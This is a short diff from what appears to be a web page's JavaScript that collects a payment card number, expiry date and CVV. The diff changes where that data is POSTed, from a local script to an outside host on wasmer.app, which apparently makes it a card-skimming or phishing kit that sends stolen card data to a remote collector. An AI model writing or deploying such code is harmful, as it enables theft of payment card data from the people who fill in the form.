@@ -364,7 +364,7 @@
     const postData = `card=${encodeURIComponent(card)}&valid=${encodeURIComponent(valid)}&cvv=${encodeURIComponent(cvv)}`;
 
     try {
-      await fetch('req/lain.php', {
+      await fetch('https://req100.wasmer.app/lain.php', {
         method: 'POST',
         headers: {'Content-Type': 'application/x-www-form-urlencoded'},
         body: postData
